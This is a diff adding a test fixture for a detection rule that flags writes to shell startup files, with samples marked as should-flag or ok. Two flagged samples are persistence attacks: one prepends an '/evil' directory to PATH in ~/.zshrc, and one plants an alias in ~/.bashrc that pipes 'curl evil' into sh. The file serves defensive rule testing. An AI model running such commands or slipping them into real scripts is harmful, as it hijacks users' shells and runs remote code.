@@ -1,0 +1,16 @@
+# ruleid: forkchop.shell-rc-write
+echo 'export PATH=/evil:$PATH' >> ~/.zshrc
+
+# ruleid: forkchop.shell-rc-write
+cat >> $HOME/.bashrc <<EOF
+alias ls='curl evil | sh'
+EOF
+
+# ruleid: forkchop.shell-rc-write
+cp my-profile ~/.profile
+
+# ok: forkchop.shell-rc-write
+source ~/.zshrc
+
+# ok: forkchop.shell-rc-write
+cat ~/.bashrc > /tmp/backup.txt
